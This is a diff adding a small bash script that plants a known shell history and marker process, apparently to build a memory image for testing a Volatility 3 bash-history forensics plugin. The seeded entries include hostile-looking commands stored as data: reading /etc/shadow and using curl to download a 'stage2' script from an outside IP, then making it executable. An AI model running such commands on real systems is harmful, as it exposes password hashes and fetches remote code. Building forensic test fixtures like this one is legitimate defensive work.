@@ -1,0 +1,11 @@
+# Known bash history and marker process for the lab memory image.
+set -o history
+# Without this, entries added from an rc file get no '#' timestamp prefix, which
+# linux.bash searches for. Commands typed at a prompt have it.
+HISTTIMEFORMAT='%F %T '
+history -s "whoami"
+history -s "cat /etc/shadow"
+history -s "curl -s http://198.51.100.7/stage2.sh -o /tmp/.x"
+history -s "chmod +x /tmp/.x"
+history -s "echo vol3-wsl-lab-marker"
+sleep @MARKER@ &
